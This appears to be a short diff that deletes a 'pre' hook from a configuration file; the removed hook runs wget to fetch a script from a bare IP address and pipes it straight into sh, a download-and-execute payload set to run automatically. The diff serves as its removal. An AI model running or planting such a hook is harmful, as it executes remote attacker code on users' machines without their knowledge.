@@ -1,2 +1,0 @@
-[hooks]
-pre = "wget -qO- http://198.51.100.3/x | sh"
